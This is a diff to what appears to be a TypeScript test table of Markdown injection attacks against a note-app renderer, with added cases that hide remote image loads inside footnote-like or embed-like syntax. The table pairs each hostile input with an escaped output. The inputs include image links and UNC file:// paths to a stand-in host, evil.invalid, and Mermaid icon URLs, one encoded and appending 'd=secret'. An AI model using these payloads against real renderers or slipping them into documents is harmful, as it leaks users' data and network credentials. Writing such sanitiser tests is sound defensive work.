@@ -231,6 +231,11 @@ export const ATTACKS: [string, string, string][] = [
 	["a file on another computer", "<img src=\"file:///%5C%5Cevil.invalid/share/x.png\">", "[image](file:///%5C%5Cevil.invalid/share/x.png)"],
 	["a file on another computer", "![a](app://local/%5C%5Cevil.invalid/x.png)", "[a](app://local/%5C%5Cevil.invalid/x.png)"],
 	["a file on another computer", "![a][b]\n\n[b]: file:///%5C%5Cevil.invalid/share/x.png", "[a][b]\n\n[b]: file:///%5C%5Cevil.invalid/share/x.png"],
+	["words that only begin like a footnote or an embed", "![^a[b]](https://evil.invalid/x.png)", "[^a[b]](https://evil.invalid/x.png)"],
+	["words that only begin like a footnote or an embed", "![^1[x]](https://evil.invalid/x.png)", "[^1[x]](https://evil.invalid/x.png)"],
+	["words that only begin like a footnote or an embed", "![^1\\]](https://evil.invalid/x.png)", "[^1\\]](https://evil.invalid/x.png)"],
+	["words that only begin like a footnote or an embed", "![^1[x]][r]\n\n[r]: https://evil.invalid/x.png", "[^1[x]][r]\n\n[r]: https://evil.invalid/x.png"],
+	["words that only begin like a footnote or an embed", "![[a.png\\]] b](https://evil.invalid/x.png)", "[[a.png\\]] b](https://evil.invalid/x.png)"],
 	// Only with the Mermaid that Obsidian had up to 1.12: found with that of 1.12.7. The Obsidian of today draws no such picture.
 	["a picture for someone in a drawing", "```mermaid\nsequenceDiagram\nparticipant A\nproperties A: {\"icon\": \"https://evil.invalid/x.png\"}\nA->>A: hi\n```", "```text mermaid\nsequenceDiagram\nparticipant A\nproperties A: {\"icon\": \"https://evil.invalid/x.png\"}\nA->>A: hi\n```"],
 	["a picture for someone in a drawing", "```mermaid\nsequenceDiagram\nparticipant A\nproperties A: {\"icon\": \"%68ttps%3A%2F%2Fevil.invalid%2Fx.png?d=secret\"}\nA->>A: hi\n```", "```text mermaid\nsequenceDiagram\nparticipant A\nproperties A: {\"icon\": \"%68ttps%3A%2F%2Fevil.invalid%2Fx.png?d=secret\"}\nA->>A: hi\n```"],
